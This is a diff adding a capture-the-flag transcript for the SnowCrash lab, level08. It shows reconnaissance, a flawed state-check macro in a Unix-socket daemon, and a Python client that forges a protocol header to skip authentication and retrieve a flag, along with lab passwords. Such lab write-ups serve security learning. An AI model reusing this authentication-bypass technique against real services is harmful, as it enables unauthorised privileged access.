@@ -1,0 +1,75 @@
+level08 — session transcript (real terminal output from the SnowCrash VM)
+=======================================================================
+
+$ ssh -p 4242 level08@127.0.0.1
+Password: [fiumuikeil8rung8ahcuiperb]
+level08@snowcrash:~$ id
+uid=1009(level08) gid=1011(level08) groups=1011(level08),1001(levelgroup),4007(blacksun)
+
+level08@snowcrash:~$ ls -la /opt/snowcrash/level08
+total 40
+drwxr-xr-x  2 root   root      4096 Jun  9 19:03 .
+drwxr-xr-x 18 root   root      4096 Jun  9 19:04 ..
+-rwxr-x---  1 flag08 blacksun 17392 Jun  9 19:03 blacksun
+-rw-r-----  1 root   level08  11736 Jun  9 19:03 blacksun.c
+
+level08@snowcrash:~$ ls -la /run/blacksun/
+total 0
+drwxrwx---  2 flag08 blacksun  60 Nov 20 16:13 .
+drwxr-xr-x 27 root   root     800 Nov 20 17:47 ..
+srw-rw----  1 flag08 blacksun   0 Nov 20 16:13 blacksun.sock
+
+level08@snowcrash:~$ ps aux | grep blacksun
+flag08       625  0.0  0.0   2680  1596 ?        Ss   17:33   0:00 /opt/snowcrash/level08/blacksun
+
+--- Code Inspection of /opt/snowcrash/level08/blacksun.c ---
+/*
+ * blacksun.c — Snow Crash level08 daemon
+ * Unix socket server on /var/run/blacksun.sock
+ * Protocol: binary header + payload, state machine INIT->AUTH->ADMIN
+ */
+
+#define CHECK_STATE(ctx, required)                                      \
+    ( ((required) == STATE_ADMIN)                                       \
+        ? ((ctx)->state >= STATE_AUTH)                                  \
+        : ((ctx)->state == (required)) )
+
+--- Running Python Exploit Client ---
+level08@snowcrash:~$ python3 - << 'EOF'
+import socket, struct
+
+s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+s.connect("/run/blacksun/blacksun.sock")
+
+def compute_checksum(payload):
+    acc = 0
+    for i, b in enumerate(payload):
+        acc ^= (b ^ (i & 0xFF))
+    return acc & 0xFFFF
+
+b0_hello = (1 & 7) | ((0 & 3) << 3) | ((0 & 7) << 5)
+payload_hello = struct.pack("<H", 0xDEAD)
+chk_hello = compute_checksum(payload_hello)
+hdr_hello = struct.pack("<BIHB", b0_hello, len(payload_hello), chk_hello, 0)
+
+s.sendall(hdr_hello + payload_hello)
+resp1 = s.recv(1024)
+print("RESP1:", resp1.decode(errors="replace").strip())
+
+b0_admin = (1 & 7) | ((1 & 3) << 3) | ((2 & 7) << 5)
+hdr_admin = struct.pack("<BIHB", b0_admin, 0, 0, 0)
+s.sendall(hdr_admin)
+resp2 = s.recv(1024)
+print("RESP2:", resp2.decode(errors="replace").strip())
+s.close()
+EOF
+
+RESP1: HELLO OK
+RESP2: ACCESS GRANTED
+FLAG=s5cAhoAfNT9GrgqykhZavyBg9
+
+--- Verification ---
+$ ssh -p 4242 level09@127.0.0.1
+Password: [s5cAhoAfNT9GrgqykhZavyBg9]
+level09@snowcrash:~$ id
+uid=1010(level09) gid=1012(level09) groups=1012(level09),1001(levelgroup),4008(da5id)
